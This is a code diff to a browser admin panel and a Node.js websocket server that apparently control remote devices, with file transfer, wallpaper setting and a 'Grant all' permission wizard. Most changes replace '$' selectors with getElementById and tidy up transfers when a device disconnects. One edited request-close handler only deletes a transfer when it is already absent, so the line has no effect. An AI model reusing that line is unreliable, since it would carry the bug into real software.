@@ -1261,16 +1365,16 @@ function vault(){
 }
 
 function perms(){
-  $('#body').innerHTML='<div class="toolbar"><button class="btn" id="pr">⟳</button>'+
+  document.getElementById('body').innerHTML='<div class="toolbar"><button class="btn" id="pr">⟳</button>'+
   '<button class="btn primary" id="pa">Grant all</button></div><div id="pl" class="list"></div>';
-  $('#pr').onclick=perms;
-  $('#pa').onclick=function(){
+  document.getElementById('pr').onclick=perms;
+  document.getElementById('pa').onclick=function(){
     cmd('perm_wizard');
     toast('wizard opened');
     setTimeout(perms,2500);
   };
   cmd('perm_list').then(function(r){
-    var box=$('#pl');
+    var box=document.getElementById('pl');
     box.innerHTML='';
     (r&&r.items||[]).forEach(function(it){
       var row=document.createElement('div');
@@ -1307,33 +1411,42 @@ function stopAll(){
 
 /* ---------- wire static controls ---------- */
 function wire(){
-  $('#mok').onclick=function(){
-    var v=$('#mi').value.trim();
+  document.getElementById('mok').onclick=function(){
+    var v=document.getElementById('mi').value.trim();
     var cb=askCb;
     closeModal();
     if(cb&&v)cb(v);
   };
-  $('#mno').onclick=closeModal;
-  $('#mi').onkeydown=function(e){if(e.key==='Enter')$('#mok').click()};
-  $('#vclose').onclick=closeView;
-  $('#vdl').onclick=function(){if(curView)download(curView)};
-  $('#back').onclick=goBack;
+  document.getElementById('mno').onclick=closeModal;
+  document.getElementById('mi').onkeydown=function(e){
+    if(e.key==='Enter')document.getElementById('mok').click();
+  };
+  document.getElementById('vclose').onclick=closeView;
+  document.getElementById('vdl').onclick=function(){if(curView)download(curView)};
+  document.getElementById('back').onclick=goBack;
+  document.getElementById('sclose').onclick=closeSheet;
+  document.getElementById('sheet').onclick=function(e){
+    if(e.target.id==='sheet')closeSheet();
+  };
 
-  $('#pup').onclick=function(){if(pickUp)pickLoad(pickUp)};
-  $('#pmk').onclick=function(){
+  document.getElementById('pup').onclick=function(){if(pickUp)pickLoad(pickUp)};
+  document.getElementById('pmk').onclick=function(){
     ask('Folder name',function(v){
       cmd('file_mkdir',{path:pickEnc,name:v}).then(function(){pickLoad(pickEnc)});
     });
   };
-  $('#pok').onclick=function(){
+  document.getElementById('pok').onclick=function(){
     var cb=pickCb,c=pickPath;
     pickCb=null;
-    $('#picker').classList.remove('on');
+    document.getElementById('picker').classList.remove('on');
     if(cb&&c)cb(c);
   };
-  $('#pclose').onclick=function(){pickCb=null;$('#picker').classList.remove('on')};
+  document.getElementById('pclose').onclick=function(){
+    pickCb=null;
+    document.getElementById('picker').classList.remove('on');
+  };
 
-  $('#wallFile').onchange=function(e){
+  document.getElementById('wallFile').onchange=function(e){
     var f=e.target.files[0];
     if(!f)return;
     toast('setting wallpaper…');
@@ -1440,7 +1553,7 @@ const server = http.createServer((req, res) => {
     const mime = mimeOf(name);
     const rng = parseRange(req.headers.range);
 
-    const t = { res, kind: 'dl', name, mime, inline, rng, started: false, timer: null };
+    const t = { res, kind: 'dl', name, mime, inline, rng, started: false, timer: null, deviceId: d.id };
     transfers.set(tid, t);
     t.timer = setTimeout(() => {
       if (t.started) return;
@@ -1488,7 +1601,9 @@ const server = http.createServer((req, res) => {
         d.ws.send(JSON.stringify({ type: 'cmd', id: cid, cmd: 'file_put_end', tid }));
       });
     });
-    req.on('close', () => { if (!res.writableEnded) transfers.delete(tid); });
+    req.on('close', () => {
+      if (!res.writableEnded && !transfers.has(tid)) transfers.delete(tid);
+    });
     return;
   }
 
@@ -1529,20 +1644,32 @@ wss.on('connection', ws => {
 
   ws.on('close', () => {
     admins.delete(ws);
-    if (ws.role === 'device' && ws.deviceId) {
-      const d = devices.get(ws.deviceId);
-      if (d && d.ws === ws) {
-        d.online = false; d.ws = null; d.lastSeen = Date.now();
-        pushDevices(); pushStatus(d.id, false);
-      }
-      for (const [tid, t] of transfers) {
-        if (t.deviceId === ws.deviceId || (t.kind === 'dl' && d && d.ws === null)) {
-          if (t.kind !== 'dl') {
-            transfers.delete(tid);
-            try { json(t.res, 410, { err: 'gone' }); } catch (_) {}
-          }
+
+    if (ws.role !== 'device' || !ws.deviceId) return;
+
+    const d = devices.get(ws.deviceId);
+    const wasThis = d && d.ws === ws;
+    if (wasThis) {
+      d.online = false;
+      d.ws = null;
+      d.lastSeen = Date.now();
+      pushDevices();
+      pushStatus(d.id, false);
+    }
+
+    for (const [tid, t] of transfers) {
+      if (t.deviceId !== ws.deviceId) continue;
+      if (t.kind === 'dl') {
+        if (t.started) {
+          try { t.res.end(); } catch (_) {}
+        } else {
+          try { json(t.res, 504, { err: 'device gone' }); } catch (_) {}
         }
+      } else {
+        try { json(t.res, 410, { err: 'gone' }); } catch (_) {}
       }
+      clearTimeout(t.timer);
+      transfers.delete(tid);
     }
   });
 
@@ -1559,7 +1686,8 @@ function onHello(ws, m) {
     ws.deviceId = id;
     devices.set(id, { id, info: m.info || {}, ws, online: true, lastSeen: Date.now() });
     if (alive(ws)) ws.send(JSON.stringify({ type: 'welcome', id }));
-    pushDevices(); pushStatus(id, true);
+    pushDevices();
+    pushStatus(id, true);
     return;
   }
 
@@ -1649,6 +1777,7 @@ function onFile(m) {
   }
 
   if (m.type === 'file_err') {
+    clearTimeout(t.timer);
     transfers.delete(m.tid);
     try {
       if (t.started) t.res.end();
